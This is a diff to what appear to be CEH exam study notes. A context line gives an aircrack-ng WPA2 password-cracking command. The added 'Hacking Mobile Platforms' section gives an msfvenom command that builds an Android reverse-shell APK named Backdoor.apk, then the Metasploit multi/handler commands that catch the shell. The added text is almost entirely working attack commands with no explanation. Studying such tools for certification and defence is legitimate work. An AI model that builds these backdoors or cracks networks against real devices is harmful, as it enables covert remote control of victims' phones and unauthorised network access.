@@ -1408,3 +1408,24 @@ Metasploit:
 ![image](https://github.com/Dlopez86/CEH/assets/145257362/e0fd36f8-c150-46e3-9ecc-77beceb8d8d6)
 
 `aircrack-ng -a2 -b [Target BSSID] -w password.txt fileWPA2.cap`
+
+
+# Hacking Mobile Platforms
+
+**Create reverse shell APK**
+
+msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=[IP] LPORT=[PORT] R > Desktop/Backdoor.apk
+
+***
+
+`msfconsole`
+
+`use exploit/multi/handler`
+
+`set payload android/meterpreter/reverse_tcp`
+
+`set LHOST [IP]`
+
+`set LPORT [PORT]`
+
+`exploit -j -z`
